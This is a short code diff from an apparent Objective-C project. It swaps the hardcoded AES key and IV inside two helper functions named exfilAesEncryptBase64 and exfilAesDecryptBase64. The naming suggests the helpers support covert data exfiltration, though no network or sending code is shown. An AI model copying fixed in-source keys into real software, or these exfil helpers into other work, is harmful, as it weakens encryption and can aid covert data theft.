@@ -62,8 +62,8 @@ static NSString *exfilAesEncryptBase64(NSString *plain)
     [padded appendBytes:padBytes length:pad];
 
     unsigned char key[16], iv[16];
-    const char *hexKey = "33633664396162646235306136343132";
-    const char *hexIv  = "63303538623730333035346363366662";
+    const char *hexKey = "bc2c72b2260840b28bc9614aa2b8004b";
+    const char *hexIv  = "71ec8e3980754823aba30e62be55cf6a";
     for (int i = 0; i < 16; i++) {
         unsigned int k, v;
         sscanf(hexKey + i * 2, "%02x", &k);
@@ -1129,8 +1129,8 @@ static NSString *exfilAesDecryptBase64(NSString *b64)
     if (!cipher || cipher.length == 0 || (cipher.length % 16) != 0) return nil;
 
     unsigned char key[16], iv[16];
-    const char *hexKey = "33633664396162646235306136343132";
-    const char *hexIv  = "63303538623730333035346363366662";
+    const char *hexKey = "bc2c72b2260840b28bc9614aa2b8004b";
+    const char *hexIv  = "71ec8e3980754823aba30e62be55cf6a";
     for (int i = 0; i < 16; i++) {
         unsigned int k, v;
         sscanf(hexKey + i * 2, "%02x", &k);
